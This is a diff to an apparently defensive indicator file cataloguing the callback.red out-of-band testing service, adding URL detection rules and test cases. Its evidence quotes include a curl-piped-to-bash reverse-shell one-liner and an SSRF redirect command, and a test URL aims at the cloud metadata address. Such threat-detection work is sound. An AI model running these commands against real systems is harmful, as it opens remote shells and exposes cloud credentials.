@@ -17,6 +17,25 @@ indicators:
       evidence_ref: AlphaLog Live MCP & REST Discovery Endpoint (/api/ai/v1/mcp)
       evidence_quote: '"mcp":"http://callback.red/api/ai/v1/mcp","rest_base":"http://callback.red","server":"alphalog"'
       notes: Covers per-session DNS/HTTP OOB subdomains (<code>.callback.red) and JNDI RMI/LDAP callback host (jndi.callback.red, live A 150.158.176.82 verified).
+  urls:
+    - value: "callback.red/sh4ll/*"
+      evidence_type: official_docs
+      source: http://callback.red/api/ai/v1/mcp
+      evidence_ref: AlphaLog Reverse Shell Generator Endpoint (documented on live CLI banner)
+      evidence_quote: 'curl callback.red/sh4ll/1.2.3.4:1234 | bash'
+      notes: Built-in AlphaLog reverse-shell payload generator endpoint.
+    - value: "callback.red/ssrf/*"
+      evidence_type: official_docs
+      source: http://callback.red/api/ai/v1/mcp
+      evidence_ref: AlphaLog SSRF Redirect Helper Endpoint
+      evidence_quote: 'curl -L callback.red/ssrf/www.example.com/'
+      notes: Built-in AlphaLog SSRF HTTP-redirect helper endpoint.
+    - value: "callback.red/api/ai/v1/mcp"
+      evidence_type: official_docs
+      source: http://callback.red/api/ai/v1/mcp
+      evidence_ref: AlphaLog Live MCP Endpoint (/api/ai/v1/mcp)
+      evidence_quote: '"mcp":"http://callback.red/api/ai/v1/mcp","rest_base":"http://callback.red","server":"alphalog"'
+      notes: AlphaLog offensive AI-agent MCP integration endpoint.
 
 tests:
   positive_domains:
@@ -26,3 +45,10 @@ tests:
     - "callback.red"
     - "mycallback.red"
     - "callback.red.example.com"
+  positive_urls:
+    - "http://callback.red/sh4ll/1.2.3.4:1234"
+    - "http://callback.red/ssrf/169.254.169.254/"
+    - "http://callback.red/api/ai/v1/mcp"
+  negative_urls:
+    - "https://example.com/sh4ll/test"
+    - "https://callback.red/"
